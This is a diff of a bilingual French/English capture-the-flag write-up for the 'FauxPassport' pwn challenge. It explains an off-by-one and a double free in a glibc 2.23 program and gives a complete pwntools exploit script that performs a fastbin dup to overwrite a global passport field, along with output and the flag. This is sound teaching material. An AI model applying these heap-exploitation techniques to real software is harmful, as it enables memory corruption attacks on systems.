+            <span class="k">if</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">exists</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="s1">&#39;chall&#39;</span><span class="p">)):</span>
+                <span class="k">return</span> <span class="n">process</span><span class="p">([</span><span class="s1">&#39;./chall&#39;</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="n">d</span><span class="p">)</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s1">&#39;binaire chall introuvable en local&#39;</span><span class="p">)</span>
+    <span class="n">host</span><span class="p">,</span> <span class="n">port</span> <span class="o">=</span> <span class="n">target</span><span class="o">.</span><span class="n">rsplit</span><span class="p">(</span><span class="s1">&#39;:&#39;</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">remote</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="nb">int</span><span class="p">(</span><span class="n">port</span><span class="p">))</span>
 
-<span class="c1"># 5) Traversée</span>
-<span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;5&#39;</span><span class="p">)</span></code></pre></div>
-<p>Test en local (avec un <code>flag.txt</code> factice) puis contre le service distant :</p>
+<span class="k">def</span><span class="w"> </span><span class="nf">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">idx</span><span class="p">,</span> <span class="n">size</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;3&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Index: &#39;</span><span class="p">,</span> <span class="nb">str</span><span class="p">(</span><span class="n">idx</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">,</span> <span class="nb">str</span><span class="p">(</span><span class="n">size</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Contents: &#39;</span><span class="p">,</span> <span class="n">data</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;declared.</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">drop</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">idx</span><span class="p">):</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;4&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Index: &#39;</span><span class="p">,</span> <span class="nb">str</span><span class="p">(</span><span class="n">idx</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Bag dropped.</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">target</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="k">else</span> <span class="s1">&#39;local&#39;</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">start</span><span class="p">(</span><span class="n">target</span><span class="p">)</span>
+
+    <span class="c1"># 1) Deux chunks de taille 0x70 (demande 0x60) pour le fastbin.</span>
+    <span class="n">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mh">0x60</span><span class="p">)</span>
+    <span class="n">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;B&#39;</span> <span class="o">*</span> <span class="mh">0x60</span><span class="p">)</span>
+
+    <span class="c1"># 2) Double free A, B, A : la glibc 2.23 ne vérifie que le sommet de la</span>
+    <span class="c1">#    fastbin (pas de tcache, pas de safe-linking).</span>
+    <span class="n">drop</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>
+    <span class="n">drop</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>
+    <span class="n">drop</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>
+
+    <span class="c1"># 3) Débordement d&#39;un octet de sign_passport() : name[8] écrase le premier</span>
+    <span class="c1">#    octet de stamp. On met 0x71 pour fabriquer un faux en-tête de chunk</span>
+    <span class="c1">#    à l&#39;adresse 0x602120 (size = 0x71).</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Name: &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">8</span> <span class="o">+</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x71</span><span class="s1">&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Signed.</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+
+    <span class="c1"># 4) Fastbin dup vers 0x602120 (passport - 0x10).</span>
+    <span class="c1">#    -&gt; malloc #1 renvoie A, on empoisonne A-&gt;fd = 0x602120.</span>
+    <span class="n">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">,</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x602120</span><span class="p">)</span> <span class="o">+</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x00</span><span class="s1">&#39;</span> <span class="o">*</span> <span class="p">(</span><span class="mh">0x60</span> <span class="o">-</span> <span class="mi">8</span><span class="p">))</span>
+    <span class="c1">#    -&gt; malloc #2 renvoie B.</span>
+    <span class="n">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;C&#39;</span> <span class="o">*</span> <span class="mh">0x60</span><span class="p">)</span>
+    <span class="c1">#    -&gt; malloc #3 renvoie A, la fastbin pointe maintenant sur 0x602120.</span>
+    <span class="n">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">2</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;D&#39;</span> <span class="o">*</span> <span class="mh">0x60</span><span class="p">)</span>
+    <span class="c1">#    -&gt; malloc #4 renvoie 0x602130 (passport.destination).</span>
+    <span class="c1">#       On écrit 8 octets de destination puis cleared = 0x1337.</span>
+    <span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;DZ</span><span class="se">\x00\x00\x00\x00\x00\x00</span><span class="s1">&#39;</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x1337</span><span class="p">)</span> <span class="o">+</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x00</span><span class="s1">&#39;</span> <span class="o">*</span> <span class="p">(</span><span class="mh">0x60</span> <span class="o">-</span> <span class="mi">16</span><span class="p">)</span>
+    <span class="n">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">3</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+
+    <span class="c1"># 5) Traversée de la frontière.</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;5&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Welcome to Algeria! &#39;</span><span class="p">)</span>
+    <span class="n">flag</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">flag</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s1">&#39;replace&#39;</span><span class="p">))</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">&#39;__main__&#39;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<p>Quelques choix de valeurs méritent d&rsquo;être explicités, car ce sont eux qui font échouer ou réussir l&rsquo;exploit. <code>stamp</code> doit valoir <code>0x71</code> et non <code>0x70</code> : le bit de poids faible <code>PREV_INUSE</code> doit être à 1 dans le champ <code>size</code> d&rsquo;un chunk alloué. La taille demandée doit être <code>0x60</code> et pas <code>0x70</code> : une demande de <code>0x70</code> donnerait un chunk de <code>0x80</code>, et la vérification de taille de la fastbin échouerait face à un faux chunk de <code>0x70</code>. Il ne faut pas mettre de newline dans les 9 octets du nom, sinon <code>sign_passport()</code> s&rsquo;arrête avant d&rsquo;écrire dans <code>stamp</code>. Enfin, après le quatrième <code>malloc</code>, l&rsquo;écriture de <code>0x60</code> octets déborde sur le tableau <code>bags</code>, situé juste après <code>passport</code> : ça n&rsquo;est pas grave car on enchaîne immédiatement sur l&rsquo;option 5 sans réutiliser les bagages. Avec une glibc moderne (tcache + safe-linking), cette technique ne fonctionnerait pas telle quelle ; ici la libc fournie est bien la <code>GNU C Library (Ubuntu GLIBC 2.23-0ubuntu11.3)</code>.</p>
+<p>Testé en local avec un <code>flag.txt</code> factice puis sur le service distant, le script affiche :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py pwn-fauxpassport.challenges.bsides.shellmates.club:11405
 [+] Opening connection to pwn-fauxpassport... on port 11405: Done
 shellmates{0ff_by_0n3_s1gn4tur3_f0rg3d_th3_st4mp}</code></pre></div>
-<h2 id="5-pourquoi-ca-marche-points-dattention">5. Pourquoi ça marche / points d&rsquo;attention</h2>
+<h2 id="le-flag">Le flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{0ff_by_0n3_s1gn4tur3_f0rg3d_th3_st4mp}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
 <ul>
-<li><strong><code>stamp</code> vaut 0x71 et non 0x70</strong> : le bit de poids faible <code>PREV_INUSE</code>
-  doit être à 1 dans le champ <code>size</code> d&rsquo;un chunk alloué.</li>
-<li><strong>La taille demandée est 0x60, pas 0x70</strong> : une demande de 0x70 donnerait
-  un chunk de 0x80 et la vérification de taille de la fastbin échouerait
-  (<code>size</code> du faux chunk = 0x71 → chunk de 0x70).</li>
-<li><strong>Ne pas mettre de newline</strong> dans les 9 octets envoyés pour le nom : sinon
-  <code>sign_passport()</code> s&rsquo;arrête avant d&rsquo;écrire dans <code>stamp</code>.</li>
-<li>Après le 4e <code>malloc</code>, l&rsquo;écriture de 0x60 octets écrase aussi le tableau
-  <code>bags</code> (juste après <code>passport</code>). Ce n&rsquo;est pas grave car on enchaîne
-  immédiatement sur l&rsquo;option 5 sans réutiliser les bagages.</li>
-<li>Avec une glibc moderne (tcache + safe-linking), cette technique ne
-  fonctionnerait pas telle quelle. Ici la libc fournie est bien la 2.23 :
-  <code>GNU C Library (Ubuntu GLIBC 2.23-0ubuntu11.3)</code>.</li>
+<li><strong>ID:</strong> 56</li>
+<li><strong>Type:</strong> dynamic</li>
+<li><strong>Files provided:</strong> <code>FauxPassport.zip</code> (<code>main.c</code>, the <code>chall</code> binary, <code>libc.so.6</code>, <code>ld-linux-x86-64.so.2</code>)</li>
 </ul>
-<h2 id="6-lecons-pour-debutants">6. Leçons pour débutants</h2>
+<blockquote>
+<p>Welcome to the Algerian borders!
+I was about to pass, but the security stopped me: &ldquo;Not so <strong>FAST</strong>!&rdquo;
+Can you get cleared?</p>
+</blockquote>
+<p>The service behaves like a customs desk. You can sign your passport (enter a name), display it, declare a bag (allocate a buffer and write into it), drop a bag (<code>free</code>), or try to cross the border to read <code>flag.txt</code>. The <code>main.c</code> source is provided along with the libc and the loader, so we know right away we will be working on a <strong>glibc 2.23</strong> heap (Ubuntu 16.04). The capitalized word <strong>FAST</strong> in the prompt clearly points at <em>fastbins</em>.</p>
+<h2 id="en-the-customs-desk-and-its-passport-in-bss">The customs desk and its passport in .bss</h2>
+<p>The binary is not PIE and we have its structure from the source. The global structures are declared like this:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="cp">#define MAX_BAGS 16</span>
+<span class="cp">#define MAX_SIZE 0x70</span>
+
+<span class="kt">char</span><span class="w">  </span><span class="o">*</span><span class="n">bags</span><span class="p">[</span><span class="n">MAX_BAGS</span><span class="p">];</span><span class="w">     </span><span class="c1">// 0x602140</span>
+<span class="kt">size_t</span><span class="w"> </span><span class="n">sizes</span><span class="p">[</span><span class="n">MAX_BAGS</span><span class="p">];</span><span class="w">    </span><span class="c1">// 0x6020a0</span>
+
+<span class="k">struct</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">name</span><span class="p">[</span><span class="mi">8</span><span class="p">];</span><span class="w">          </span><span class="c1">// 0x602120</span>
+<span class="w">    </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">long</span><span class="w"> </span><span class="n">stamp</span><span class="p">;</span><span class="w">   </span><span class="c1">// 0x602128</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">destination</span><span class="p">[</span><span class="mi">8</span><span class="p">];</span><span class="w">   </span><span class="c1">// 0x602130</span>
+<span class="w">    </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">long</span><span class="w"> </span><span class="n">cleared</span><span class="p">;</span><span class="w"> </span><span class="c1">// 0x602138</span>
+<span class="p">}</span><span class="w"> </span><span class="n">__attribute__</span><span class="p">((</span><span class="n">aligned</span><span class="p">(</span><span class="mi">16</span><span class="p">)))</span><span class="w"> </span><span class="n">passport</span><span class="p">;</span></code></pre></div>
+<p>The addresses come from the binary symbols, and their ordering is interesting:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>00000000006020a0 B sizes
+0000000000602120 B passport
+0000000000602140 B bags</code></pre></div>
+<p>The passport sits immediately before the <code>bags</code> array, and its fields are contiguous:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Offset</th>
+<th>Address</th>
+<th>Field</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>+0x00</td>
+<td><code>0x602120</code></td>
+<td><code>name[8]</code></td>
+</tr>
+<tr>
+<td>+0x08</td>
+<td><code>0x602128</code></td>
+<td><code>stamp</code></td>
+</tr>
+<tr>
+<td>+0x10</td>
+<td><code>0x602130</code></td>
+<td><code>destination</code></td>
+</tr>
+<tr>
+<td>+0x18</td>
+<td><code>0x602138</code></td>
+<td><code>cleared</code></td>
+</tr>
+</tbody>
+</table></div>
+<p>For the border to open, <code>passport.cleared</code> must equal <code>0x1337</code>:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">passport</span><span class="p">.</span><span class="n">cleared</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="mh">0x1337</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;[-] Not cleared. Back of the queue.&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="k">return</span><span class="p">;</span>
+<span class="p">}</span></code></pre></div>
+<h2 id="en-one-byte-too-many-in-sign_passport">One byte too many in sign_passport()</h2>
+<p>The function that fills in the name contains a slightly too generous loop:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;=</span><span class="w"> </span><span class="mi">8</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">passport</span><span class="p">.</span><span class="n">name</span><span class="p">[</span><span class="n">i</span><span class="p">],</span><span class="w"> </span><span class="mi">1</span><span class="p">)</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="mi">1</span><span class="p">)</span><span class="w"> </span><span class="k">break</span><span class="p">;</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">passport</span><span class="p">.</span><span class="n">name</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="sc">&#39;\n&#39;</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">passport</span><span class="p">.</span><span class="n">name</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">        </span><span class="k">break</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span></code></pre></div>
+<p>The condition goes up to <code>i = 8</code> inclusive, while <code>name</code> is only 8 bytes (indices <code>0..7</code>). The ninth byte that gets read therefore lands in <code>passport.stamp</code>, the next field. Since <code>stamp</code> starts at zero, we can set its least significant byte to any value we like, provided we do not send a newline before it. A single byte is enough to turn it into <code>0x71</code>, and we will see why that <code>0x71</code> is exactly what we need.</p>
+<h2 id="en-a-fastbin-that-forgets-to-reset-the-pointer">A fastbin that forgets to reset the pointer</h2>
+<p>The second weakness is in <code>drop_bag()</code>:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">void</span><span class="w"> </span><span class="nf">drop_bag</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">long</span><span class="w"> </span><span class="n">idx</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">get_idx</span><span class="p">();</span>
+<span class="w">    </span><span class="n">free</span><span class="p">(</span><span class="n">bags</span><span class="p">[</span><span class="n">idx</span><span class="p">]);</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;[+] Bag dropped.&quot;</span><span class="p">);</span>
+<span class="p">}</span></code></pre></div>
+<p>After the <code>free</code>, <code>bags[idx]</code> is not set back to <code>NULL</code>. We can therefore free the same pointer twice, or reuse an already freed pointer. And the bundled libc is old, which makes this very permissive: no tcache (introduced in 2.26), no safe-linking (introduced in 2.32), and the fastbin double-free check only inspects the current head of the list (<code>if (old == p) error</code>). The classic <strong>A, B, A</strong> sequence goes through without complaint, because B is at the head between the two frees of A.</p>
+<h2 id="en-forging-a-fake-chunk-inside-the-passport">Forging a fake chunk inside the passport</h2>
+<p>The goal is to get a <code>malloc()</code> to return a pointer inside the passport, then write to it through <code>declare_bag()</code> to store <code>0x1337</code> in <code>cleared</code>. The allocation logic is:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">unsigned</span><span class="w"> </span><span class="kt">long</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">read_num</span><span class="p">();</span>
+<span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">size</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">0</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">&gt;</span><span class="w"> </span><span class="n">MAX_SIZE</span><span class="p">)</span><span class="w"> </span><span class="k">return</span><span class="p">;</span><span class="w">   </span><span class="c1">// MAX_SIZE = 0x70</span>
+<span class="n">bags</span><span class="p">[</span><span class="n">idx</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">malloc</span><span class="p">(</span><span class="n">size</span><span class="p">);</span>
+<span class="n">sizes</span><span class="p">[</span><span class="n">idx</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">size</span><span class="p">;</span>
+<span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">bags</span><span class="p">[</span><span class="n">idx</span><span class="p">],</span><span class="w"> </span><span class="n">size</span><span class="p">);</span></code></pre></div>
+<p>We pick a request of <code>0x60</code> bytes: glibc adds a <code>0x10</code> header and aligns, producing a chunk of size <strong>0x70</strong> (fastbin index 5). The <code>size</code> field of a chunk that size must be <code>0x71</code> (size <code>0x70</code> plus the <code>PREV_INUSE</code> bit). Now look at the memory at address <code>0x602120</code> (the start of <code>passport</code>):</p>
+<ul>
+<li><code>0x602120</code>: <code>prev_size</code>, overlapping the 8 bytes of <code>name</code> (their value does not matter);</li>
+<li><code>0x602128</code>: <code>size</code>, overlapping <code>stamp</code>, which we just set to <strong>0x71</strong> thanks to the <code>sign_passport()</code> off-by-one.</li>
+</ul>
+<p>We thus have a <strong>valid fake chunk header</strong> at <code>0x602120</code>. If the fastbin points to that address, the next <code>malloc(0x60)</code> checks that <code>chunksize(fake) == 0x70</code> (yes, <code>stamp == 0x71</code>) and returns <code>fake + 0x10 = 0x602130</code>, i.e. <code>passport.destination</code>. Writing to that buffer writes the first 8 bytes into <code>destination</code>, then the next 8 into <code>cleared</code>: we just have to put <code>0x1337</code> there.</p>
+<h2 id="en-a-b-a-to-poison-the-fastbin">A, B, A to poison the fastbin</h2>
+<p>With two chunks A (bag 0) and B (bag 1) of size 0x70, the double free unfolds as follows:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>free(A) : fastbin = A
+free(B) : fastbin = B -&gt; A
+free(A) : fastbin = A -&gt; B -&gt; A   (the check only looks at the head: B != A)</code></pre></div>
+<p>Then we chain the <code>0x60</code> allocations:</p>
 <ol>
-<li>Toujours lire la source <strong>et</strong> vérifier la version de libc : les
-   protections heap changent énormément selon la version.</li>
-<li>Un off-by-one sur un champ global peut servir à fabriquer un faux en-tête
-   de chunk (ici le <code>size</code> 0x71).</li>
-<li>En glibc 2.23, <code>free(A); free(B); free(A)</code> contourne la vérification de
-   double free des fastbins.</li>
-<li>Le but n&rsquo;est pas toujours d&rsquo;écrire sur une adresse de la libc : viser un
-   champ global (<code>.bss</code>) est souvent plus simple quand le binaire n&rsquo;est pas
-   PIE.</li>
-<li>Penser à convertir les valeurs en little-endian avec <code>p64()</code>.</li>
+<li><code>malloc(0x60)</code> returns <strong>A</strong>. The list head becomes <strong>B</strong>. We write A&rsquo;s <code>fd</code> field = <code>0x602120</code> (the fake chunk).</li>
+<li><code>malloc(0x60)</code> returns <strong>B</strong>. The list head becomes A.</li>
+<li><code>malloc(0x60)</code> returns <strong>A</strong>. The list head becomes A-&gt;fd = <code>0x602120</code>.</li>
+<li><code>malloc(0x60)</code> returns the fake chunk <code>0x602130</code>. We write <code>destination</code> and then <code>cleared = 0x1337</code>.</li>
 </ol>
+<p>All that remains is to choose option 5 to cross the border.</p>
+<h2 id="en-the-full-exploit-script">The full exploit script</h2>
+<p>The <code>challenges/pwn/fauxpassport/solve.py</code> script chains all these steps, either locally or against the remote service:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">Exploit FauxPassport (pwn, BSides Algiers 2k26) — glibc 2.23 fastbin dup.</span>
+
+<span class="sd">Usage:</span>
+<span class="sd">  python3 solve.py local</span>
+<span class="sd">  python3 solve.py pwn-fauxpassport.challenges.bsides.shellmates.club:11405</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">start</span><span class="p">(</span><span class="n">target</span><span class="p">):</span>
+    <span class="k">if</span> <span class="n">target</span> <span class="o">==</span> <span class="s1">&#39;local&#39;</span><span class="p">:</span>
+        <span class="n">here</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">))</span>
+        <span class="c1"># Le dossier extrait de l&#39;archive s&#39;appelle FauxPassport/</span>
+        <span class="k">for</span> <span class="n">d</span> <span class="ow">in</span> <span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">here</span><span class="p">,</span> <span class="s1">&#39;FauxPassport&#39;</span><span class="p">),</span> <span class="n">here</span><span class="p">):</span>
+            <span class="k">if</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">exists</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="s1">&#39;chall&#39;</span><span class="p">)):</span>
+                <span class="k">return</span> <span class="n">process</span><span class="p">([</span><span class="s1">&#39;./chall&#39;</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="n">d</span><span class="p">)</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s1">&#39;binaire chall introuvable en local&#39;</span><span class="p">)</span>
+    <span class="n">host</span><span class="p">,</span> <span class="n">port</span> <span class="o">=</span> <span class="n">target</span><span class="o">.</span><span class="n">rsplit</span><span class="p">(</span><span class="s1">&#39;:&#39;</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">remote</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="nb">int</span><span class="p">(</span><span class="n">port</span><span class="p">))</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">declare</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">idx</span><span class="p">,</span> <span class="n">size</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;3&#39;</span><span class="p">)</span>
